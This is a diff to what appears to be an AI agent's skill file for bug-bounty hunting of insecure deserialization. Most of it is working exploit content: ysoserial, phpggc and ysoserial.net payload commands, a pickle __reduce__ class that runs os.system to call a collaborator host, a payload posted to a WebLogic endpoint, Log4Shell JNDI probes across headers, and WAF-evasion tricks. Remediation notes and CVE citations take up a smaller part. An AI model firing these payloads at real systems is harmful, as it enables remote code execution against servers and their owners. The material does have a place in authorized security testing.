@@ -130,92 +130,87 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 - **Advisory mode** (default): You provide methodology, payloads, and analysis. The user executes commands.
 - **Execution mode**: If the user has a declared scope in openswarm (`findings_init()`), you may compose commands for the user to run.
-
 ## Skill Methodology (Inlined)
-
-# HUNT-DESERIALIZATION — Insecure Deserialization
 
 ## Crown Jewel Targets
 
-Deserialization bugs are almost always Critical — they lead directly to RCE without prerequisite conditions.
+Insecure deserialization is almost always Critical — it leads directly to RCE without prerequisite conditions. Any sink that unpickles/unserializes attacker-controlled bytes is a code-execution primitive.
 
 **Highest-value chains:**
-- **Java ysoserial gadget chains** — CommonsCollections, Spring, JNDI, Groovy gadgets → full OS command execution
-- **PHP Object Injection** — `__wakeup` / `__destruct` magic methods → file write / RCE
-- **Python pickle** — `pickle.loads(attacker_data)` → `__reduce__` → `os.system('id')`
-- **.NET BinaryFormatter** — TypeConfuseDelegate gadget chain → RCE
-- **Ruby Marshal.load** — Gem::Requirement, Gem::Installer gadgets → RCE
-- **JNDI injection** — Log4Shell pattern: `${jndi:ldap://attacker/a}` → class load → RCE
+- **Java ysoserial gadget chains** — CommonsCollections, CommonsBeanutils, Groovy, Spring, Hibernate, JRMPClient → full OS command execution (CVE-2015-4852 genesis)
+- **PHP Object Injection** — `unserialize()` / `__wakeup` / `__destruct` magic methods → arbitrary function invoke, file ops, RCE (Rockstar #210741)
+- **PHAR deserialization** — no `unserialize()` needed; any file op on `phar://` (file_exists, getimagesize, include) triggers metadata unserialize; embeddable in valid images (Concrete CMS #921288, #1063039)
+- **Python pickle** — `pickle.loads()` → `__reduce__` → `os.system()`; alive in LLM infra (vLLM CVE-2025-32444 over unauthenticated ZMQ)
+- **.NET BinaryFormatter / ViewState** — TypeConfuseDelegate gadget chain; `__VIEWSTATE` without MAC or with leaked machineKey → RCE (CVE-2019-18935, CVE-2020-0688)
+- **Ruby Marshal.load** — Gem::Installer/Gem::Requirement universal gadget → RCE
+- **Node.js** — node-serialize `unserialize()` eval-based RCE (`_$$ND_FUNC$$_` marker) (CVE-2017-5941)
+- **JNDI / Log4Shell** — `${jndi:ldap://attacker/a}` → class load → RCE (CVE-2021-44228)
+- **Non-HTTP transports** — Redis/ZMQ/WebSocket/MQ feeding pickle to LLM or app-server stacks
+
+**Asset types that pay most:**
+- Session cookies (PHP session, Java custom, DNN cookie), `__VIEWSTATE`/`__VIEWSTATEGENERATOR`, `rememberMe=` (Apache Shiro)
+- RMI/JMX/T3/EJB invoker servlets: `/wls-wsat/`, `/invoker/`, `/jmx-console/`, `EJBInvokerServlet`, `JMXInvokerServlet`
+- File uploads that reach a `phar://`-capable path (image processors, importers)
+- JMS `ObjectMessage`, MQ/RabbitMQ/ActiveMQ, ZeroMQ/WebSocket nodes feeding pickle (vLLM, SGLang, LightLLM)
+- Auth'd endpoints with binary/base64 blobs (JWT-payload fields, model-loading APIs)
 
 ---
 
 ## Attack Surface Signals
 
-### Detection Patterns
 ```bash
-# Java serialized objects start with AC ED 00 05 (hex) or rO0A (base64)
-echo "rO0ABXQ=" | base64 -d | xxd | head -1  # shows: ac ed 00 05
+# Magic bytes — grep traffic/cookies/bodies for serialized blobs
+echo "rO0ABXQ=" | base64 -d | xxd | head -1        # Java: ac ed 00 05 (base64 rO0A)
+echo "AAEAAAD/" | base64 -d | xxd | head -1        # .NET BinaryFormatter: 00 01 00 00 00
+printf '\x04\x08' | xxd                            # Ruby Marshal
+printf '\x80\x03' | xxd                            # Python pickle proto 3
 
-# PHP serialization: O:8:"stdClass":0:{}
-# Python pickle: starts with \x80\x04 (protocol 4) or \x80\x02
-
-# Apache Shiro: rememberMe cookie present
+# Apache Shiro rememberMe cookie
 curl -sI https://$TARGET/ | grep -i "Set-Cookie.*rememberMe"
 
-# Log4j: test user-controlled fields for JNDI interpolation
-curl -H 'User-Agent: ${jndi:dns://COLLAB_HOST/a}' https://$TARGET/
+# Log4Shell probe on user-controlled fields
+curl -s https://$TARGET/ -H 'User-Agent: ${jndi:dns://COLLAB_HOST/a}'
 ```
 
-### Header / Cookie Signals
 ```
 Content-Type: application/x-java-serialized-object
-Cookie containing rO0= prefix (Java base64 serialized)
-Cookie: rememberMe= (Apache Shiro)
-Cookie: _VIEWSTATE (ASP.NET ViewState without encryption)
-Endpoints: /remoting/, /invoker/, /jmx-console/, /wls-wsat/
+Cookie containing rO0= prefix (Java base64) / gASV... (pickle) / AAEAAAD/... (.NET)
+Cookie: rememberMe= (Shiro) / __VIEWSTATE (ViewState)
+Endpoints: /remoting/, /invoker/, /jmx-console/, /wls-wsat/, /cgi-bin/... EJB
+PHP serialize tokens in plaintext: O:8:"stdClass":... / a:... / s:...
+Node serialized JSON containing "_$$ND_FUNC$$_"
 ```
+
+**Magic-byte fingerprint table:**
+| Format | Signature |
+|---|---|
+| Java Object Stream | `AC ED 00 05` / base64 `rO0AB...` |
+| PHP serialize | `O:` / `a:` / `s:` / `i:` tokens (plaintext) |
+| Python pickle | `\x80\x02`/`\x80\x03`, proto-0 c0; base64 `gASV...` (may be zlib'd) |
+| Ruby Marshal | `\x04\x08` |
+| .NET BinaryFormatter | `\x00\x01\x00\x00\x00` / base64 `AAEAAAD/...` |
+| .NET ViewState | base64 blob in `__VIEWSTATE`, ends with `=` |
+| Node serialized | JSON with `_$$ND_FUNC$$_` |
 
 ---
 
 ## Step-by-Step Hunting Methodology
 
-### Phase 1 — Java Deserialization (ysoserial)
+### Phase 1 — Map deserialization sinks
+Find every place the app accepts binary/base64/plaintext serialized data: session cookies, ViewState, JWT-payload fields, file uploads (PHAR), MQ/JMS, RMI/JMX/T3 ports. Grep source if available (`unserialize(`, `pickle.loads`, `readObject`, `Marshal.load`, `BinaryFormatter`, `yaml.load`). Fingerprint magic bytes in every response/cookie.
+
+### Phase 2 — OOB detection first (never blind-fire RCE)
+Use an OOB callback payload to confirm the sink is reached before full exploitation:
 ```bash
-# Install ysoserial
-wget https://github.com/frohoff/ysoserial/releases/latest/download/ysoserial-all.jar
+interactsh-client -v -n 5        # or: openswarm-oob start
 
-# Generate OOB detection payload
-java -jar ysoserial-all.jar CommonsCollections6 \
-  'curl http://COLLAB_HOST/ysoserial' | base64 -w0
+# Java: URLDNS/CommonsCollections to collab
+java -jar ysoserial-all.jar CommonsCollections6 'curl http://COLLAB_HOST/ysoserial' | base64 -w0
 
-# Send as body or cookie
-java -jar ysoserial-all.jar CommonsCollections6 'id > /tmp/pwned' | base64 | \
-  curl -s https://$TARGET/wls-wsat/CoordinatorPortType \
-    -H "Content-Type: application/x-java-serialized-object" \
-    --data-binary @-
+# PHP: phpggc chain to collab
+php phpggc Laravel/RCE5 system 'curl http://COLLAB_HOST/php-rce' | base64
 
-# Apache Shiro exploit (default AES key)
-python3 shiro_exploit.py -u https://$TARGET/ -c "id"
-```
-
-### Phase 2 — PHP Object Injection
-```bash
-# Find unserialize() calls in source
-grep -r "unserialize(" --include="*.php" .
-
-# Inject test: O:8:"stdClass":1:{s:4:"test";s:5:"value";}
-# Send in cookie, POST param, or hidden form field
-# If error changes → deserialization confirmed
-
-# Craft gadget chain using phpggc
-git clone https://github.com/ambionics/phpggc
-php phpggc -l  # list chains
-php phpggc Laravel/RCE5 system id | base64
-```
-
-### Phase 3 — Python Pickle
-```bash
-# Generate OOB payload
+# Python pickle
 python3 -c "
 import pickle, os, base64
 class Exploit(object):
@@ -223,77 +218,167 @@ class Exploit(object):
         return (os.system, ('curl http://COLLAB_HOST/pickle-rce',))
 print(base64.b64encode(pickle.dumps(Exploit())).decode())
 "
+```
 
-# Send as cookie or POST body
+### Phase 3 — Java deserialization (ysoserial)
+```bash
+# Send as body or cookie to a reachable sink
+java -jar ysoserial-all.jar CommonsCollections6 'id > /tmp/pwned' | base64 | \
+  curl -s https://$TARGET/wls-wsat/CoordinatorPortType \
+    -H "Content-Type: application/x-java-serialized-object" \
+    --data-binary @-
+
+# JBoss EJBInvokerServlet / JMXInvokerServlet (Starbucks #153026 pattern)
+# Apache Shiro (default AES key): python3 shiro_exploit.py -u https://$TARGET/ -c "id"
+# Confirm sink with AC ED 00 05 probe + SerializationDumper before gadget fire
+```
+
+### Phase 4 — PHP / PHAR
+```bash
+# unserialize() in cookies, POST params, hidden fields — inject object tokens, observe error change
+# O:8:"stdClass":1:{s:4:"test";s:5:"value";}
+
+# PHAR: no unserialize() needed. Embed phar metadata in a valid JPEG/GIF via phar-composer,
+# upload it, then trigger any file op on phar:// via a path-traversal/LFI param
+# (getimagesize, file_exists, include, exif_read_data)
+# Concrete CMS #921288 / #1063039 pattern
+```
+
+### Phase 5 — Python pickle
+```bash
 curl -s https://$TARGET/api/load-model \
   -H "Content-Type: application/octet-stream" \
-  --data-binary @payload.pkl
+  --data-binary @payload.pkl    # Airflow XCom pickle (#2334460), vLLM/SGLang ZMQ patterns
+# Check pickle on non-HTTP sockets too: Redis, ZeroMQ, WebSocket (CVE-2025-32444)
 ```
 
-### Phase 4 — .NET ViewState
+### Phase 6 — .NET ViewState
 ```bash
-# Check if ViewState is unsigned (MAC disabled)
-# Look for __VIEWSTATE in HTML source without __VIEWSTATEMAC
-
-# YSoSerial.Net
-dotnet YSoSerial.exe -f BinaryFormatter -g TypeConfuseDelegate \
-  -c "cmd /c curl http://COLLAB_HOST/viewstate-rce" -o base64
+# Is __VIEWSTATE present WITHOUT __VIEWSTATEMAC? -> forge ObjectStateFormatter directly
+# MAC on but machineKey leaked/static (CVE-2020-0688) -> MSViewStateGenerator
+# ysoserial.net: YSoSerial.exe -f BinaryFormatter -g TypeConfuseDelegate -c "cmd /c ..." -o base64
 ```
 
-### Phase 5 — Log4Shell / JNDI
+### Phase 7 — JNDI / Log4Shell
 ```bash
-# Test all user-controlled inputs
 COLLAB="COLLAB_HOST"
 for HEADER in "User-Agent" "X-Forwarded-For" "Referer" "X-Api-Version" "Accept-Language"; do
   curl -s https://$TARGET/ -H "$HEADER: \${jndi:dns://$COLLAB/$HEADER}" &
 done
-
-# Test POST body fields
 curl -s -X POST https://$TARGET/api/login \
   -H "Content-Type: application/json" \
   -d "{\"username\": \"\${jndi:ldap://$COLLAB/a}\"}"
+# Any user-controlled field: headers, JSON body, XML, log fields, email templates
 ```
 
-### Phase 6 — Ruby Marshal
-```bash
-# Look for Marshal.load in source
-grep -r "Marshal.load\|Marshal.restore" --include="*.rb" .
-
-# Gem::Requirement gadget chain via marshalable objects
-# Use ruby-advisory-db gadgets
-```
+### Phase 8 — Validate & report
+Confirm code execution (command output in response) or OOB DNS/HTTP callback. Then `validate_poc()` and log as Critical.
 
 ---
 
-## Chain Table
+## Payload & Detection Patterns
 
-| Deserialization signal | Chain to | Impact |
-|-----------------------|----------|--------|
-| Any deser RCE | /etc/passwd + id output | Prove arbitrary command execution |
-| RCE as low-privilege user | Find SUID binaries / sudo rules | Privilege escalation → root |
-| Blind RCE (OOB callback) | DNS callback → confirm exec | Sufficient for Critical PoC |
-| Log4Shell | LDAP → JNDI → class load | Full RCE on JVM process |
-
----
-
-## Automation
-```bash
-# OOB listener
-interactsh-client -v -n 5       # or: openswarm-oob start
-
-# JNDI exploit kit
-git clone https://github.com/pimps/JNDI-Exploit-Kit
-```
+- **Witness payloads (prove the sink before gadget chains):**
+  - PHP: `O:8:"stdClass":1:{s:4:"test";s:2:"1";}` → observe object tokens
+  - Java: `AC ED 00 05` probe + SerializationDumper to confirm ObjectInputStream
+  - Python: `pickle.loads` of a `__reduce__` returning `os.system` — OOB first
+- **Gadget chains (no RCE gadget in app code needed):** ysoserial (CommonsCollections1-7, CommonsBeanutils1, Groovy1, Hibernate, Spring1/2, Jdk7u21, URLDNS detection), phpggc (Monolog/RCE1, Guzzle, Laravel), ysoserial.net (TypeConfuseDelegate, TextFormattingRunProperties, ActivitySurrogateSelector), Ruby universal gadget, Node `_$$ND_FUNC$$_`.
+- **Non-HTTP transports:** ZeroMQ/WebSocket/Redis feeding pickle (vLLM CVE-2025-32444), RabbitMQ/ActiveMQ ObjectMessage, JMS ObjectMessage.
+- **WAF evasion:** base64+zlib/URL-encode chains, chunked TE, split magic bytes across params, `text/plain` vs JSON content types, double URL-encoding. Magic bytes survive decode — WAF should decode-then-scan.
 
 ---
 
-## Validation
+## Common Root Causes
 
-- ✅ DNS/HTTP callback from COLLAB host: blind deserialization confirmed
-- ✅ Command output in response: full RCE confirmed
+1. Blind `readObject()` / `pickle.loads` / `unserialize()` on request-originated data with no allowlist.
+2. Missing `ObjectInputFilter`/`AllowedSerializationClasses` (Java), no `yaml.safe_load` (Python), no `allowed_classes=[]` (PHP), no `SerializationBinder` (.NET).
+3. Exposing RMI/JMX/T3/EJB invoker servlets to the network (WebLogic `InvokerTransformer`, `iiop`/`t3`, JBoss `EJBInvokerServlet`/`JMXInvokerServlet`).
+4. Using native serialization for state/cookies instead of signed, non-executable tokens (JWT/HMAC) — DNN cookie deserialization (#876708), Airflow XCom pickle (#2334460).
+5. ViewState without MAC, or MAC with a leaked/static machineKey (CVE-2020-0688).
+6. PHAR wrapper reachable from user-controlled paths (upload → file op on `phar://`).
+7. LLM/infra stacks accepting pickle over unauthenticated inter-node sockets (ZMQ, Redis, WebSocket — CVE-2025-32444).
+8. Unsafe `yaml.load()` / `load()` accepting object tags (Ruby YAML psych unsafe, Python PyYAML).
 
-**Severity:** Almost always **Critical** — RCE with server process privileges.
-- CVSS 3.1: Critical (9.8 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H) — RCE via deserialization
+**Remediation:** prefer JSON/MessagePack/protobuf; strict class allowlists; HMAC-sign+encrypt serialized payloads; filter magic bytes in WAF; disable/authenticate RMI/JMX/T3; ACL ZMQ/Redis bind addresses.
+
+---
+
+## Bypass Techniques
+
+- **Gadget chains in libraries** — no app RCE gadget required; only a reachable deserialization sink (ysoserial/phpggc compose library chains).
+- **PHAR without unserialize()** — any file op on `phar://` triggers metadata unserialize; embed in valid images to bypass upload filters.
+- **ViewState forgery** — MAC disabled → direct ObjectStateFormatter; machineKey leaked → MSViewStateGenerator.
+- **Cookie/session smuggling** — serialize attacker object into a signed/plaintext session cookie the app unpickles.
+- **Non-HTTP sinks** — JMS ObjectMessage, RMI/JMX invokers, ZeroMQ/WebSocket pickle feeding.
+- **WAF evasion** — base64+zlib/URL-encode chains, chunked TE, magic-byte splitting across params, content-type confusion, double-URL-encoding.
+
+---
+
+## Gate 0 Validation
+
+- **RCE is not proven until you get evidence:** command output in the response (e.g., `id`) or an OOB DNS/HTTP callback to a collaborator you control. A reflected payload or a crash is NOT a finding.
+- **Detection vs exploitation:** confirm the sink first with a witness/magic-byte probe (`AC ED 00 05`, `O:` tokens, `\x80\x03`), then fire gadget chains with OOB callbacks. Never blind-fire RCE against a production target.
+- **Severity:** almost always Critical (CVSS 9.8 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H) when the sink is network-reachable and unauthenticated. RCE as low-priv user still Critical — privilege escalation is a follow-on.
+- **OOB gate:** for blind sinks, the collaborator callback IS the proof — capture the DNS/HTTP interaction, not just the request.
+
+---
+
+## Real Impact Examples
+
+1. **Java deserialization RCE on app servers** — ysoserial chain against WebLogic/JBoss → OS command execution as the application user (CVE-2015-4852 genesis).
+2. **PHP unserialize → arbitrary function invoke** — Rockstar Games: attacker-controlled `unserialize()` reached magic-method gadgets → RCE (Critical, CVSS 10.0).
+3. **PHAR deserialization → arbitrary file delete** — Concrete CMS: image-embedded phar metadata triggered via file op → arbitrary file delete (and RCE with gadget chains).
+4. **ViewState RCE** — Telerik UI `.NET` ObjectStateFormatter deserialization (CVE-2019-18935), mass-exploited; Exchange machineKey forgery (CVE-2020-0688).
+5. **Pickle RCE in LLM infrastructure** — vLLM Mooncake pickle over unauthenticated ZeroMQ sockets bound to all interfaces (CVE-2025-32444, CVSS 10.0); SGLang/LightLLM advisory family shows the class is alive.
+6. **Cookie deserialization on DNN** — DoD: DNN cookie deserialization → OS command injection (#876708).
+7. **Airflow XCom pickle** — Internet Bug Bounty: pickle deserialization in XComs → RCE (#2334460).
+
+---
+
+## Disclosed Report Citations
+
+### Verified H1 reports
+
+- **H1 #210741** — Rockstar Games: "Unserialize leading to arbitrary PHP function invoke" — generic PHP `unserialize()` on attacker-controlled input reached magic-method gadgets → arbitrary function call / RCE (Critical, CVSS 10.0). Lesson: any reachable `unserialize()` on untrusted data is a code-execution sink.
+- **H1 #921288** — Concrete CMS: "Arbitrary file delete via PHAR deserialization" — phar metadata deserialized via a file operation on `phar://`; gadget → arbitrary file delete (and RCE with chains). Lesson: PHAR needs no `unserialize()` call — test every user-influenced file op with a phar payload.
+- **H1 #876708** — U.S. Dept of Defense: "Remote Code Execution through DNN Cookie Deserialization" — deserialization → OS command injection via a serialized cookie. Lesson: cookie deserialization is a first-class sink; test auth cookies that look like serialized blobs.
+- **H1 #153026** — Starbucks: "Java Deserialization RCE via JBoss JMXInvokerServlet/EJBInvokerServlet" — exposed JBoss invoker servlets reachable → ysoserial RCE. Lesson: RMI/JMX/EJB invoker servlets on the network are direct RCE surface.
+- **H1 #410237** — Vanilla: "ImportController index file_exists Unserialize Remote Code Execution" — `file_exists` on an attacker-influenced path triggered unserialize → RCE. Lesson: file-op sinks (file_exists, getimagesize) on user paths are unserialize triggers.
+- **H1 #1063039** — Concrete CMS: "Phar Deserialization Vulnerability via Logging Settings" — phar deserialization reachable through a settings/logging path. Lesson: second-order PHAR — reach the phar wrapper via a config/logging feature, not only upload.
+- **H1 #2334460** — Internet Bug Bounty: "Pickle deserialization vulnerability in XComs" (Apache Airflow) — pickle deserialization in the XComs feature → RCE. Lesson: data-pipeline features that pass Python objects between workers are pickle sinks.
+- **H1 #423118** — U.S. Dept of Defense: "Unencrypted __VIEWSTATE parameter" — ViewState present without MAC/encryption → forgeable. Lesson: `__VIEWSTATE` without MAC is a direct forge target.
+
+### CVE references
+
+- **CVE-2015-4852** — Java deserialization RCE (Commons-Collections gadget) via WebLogic/JBoss/OpenNMS — genesis of ysoserial.
+- **CVE-2017-5941** — node-serialize RCE via `unserialize()` eval.
+- **CVE-2019-18935** — Telerik UI RCE via .NET ObjectStateFormatter (ViewState), mass-exploited.
+- **CVE-2020-0688** — Exchange static/leaked machineKey → forged ViewState → RCE.
+- **CVE-2021-44228** — Log4Shell (Log4j2 JNDI lookup).
+- **CVE-2023-29017** — vm2 sandbox escape (Node).
+- **CVE-2025-32444** — vLLM Mooncake pickle RCE over unauthenticated ZeroMQ sockets, CVSS 10.0.
+
+---
+
+## Validation Subagent
+
+- Re-run each PoC in an independent context: confirm the serialized blob is deserialized (magic-byte/witness probe), then confirm code execution via collaborator DNS/HTTP callback or command output in response.
+- Confirm the OOB callback is a *real* interaction from the target (distinguish from scanner noise); capture the raw interaction.
+- For ViewState/Shiro, confirm the exact vulnerable configuration (MAC disabled, machineKey known, default Shiro key) before claiming RCE.
+- Verify the gadget chain is appropriate for the target stack (Java version, library versions) — a failed chain is not a false negative on the sink.
+- Ensure no blind destructive payload was fired; PoCs must be OOB or read-only (`id`, `whoami`, DNS/HTTP callback) unless the program authorizes destructive testing.
+- Confirm the finding is not a false positive from the app merely reflecting or echoing the payload — require execution evidence.
+
+---
+
+## Related Skills & Chains
+
+- **`hunt-rce`** — Deserialization is a direct RCE path; gadget chains, template-engine escapes, and command injection are the sibling classes. Chain: deser RCE → post-exploitation.
+- **`hunt-lfi`** — PHAR deserialization rides on file-op sinks; LFI/RFI + phar wrapper = unserialize trigger. Chain: LFI param → phar:// → RCE.
+- **`hunt-api-misconfig`** — Model-loading/import endpoints (pickle), MQ/JMS message bodies, and auth'd blob endpoints are the modern sinks.
+- **`hunt-llm-ai`** — LLM infra (vLLM/SGLang/LightLLM) pickle over ZMQ/WebSocket is the current frontier (CVE-2025-32444).
+- **`hunt-jwt-crypto`** — Prefer JWT/HMAC signed tokens over native serialization for session state — the fix-side of the class.
+- **`triage-validation`** — RCE requires execution evidence (collaborator callback or command output), not payload reflection. Apply the OOB gate before logging.
 
 ---
 
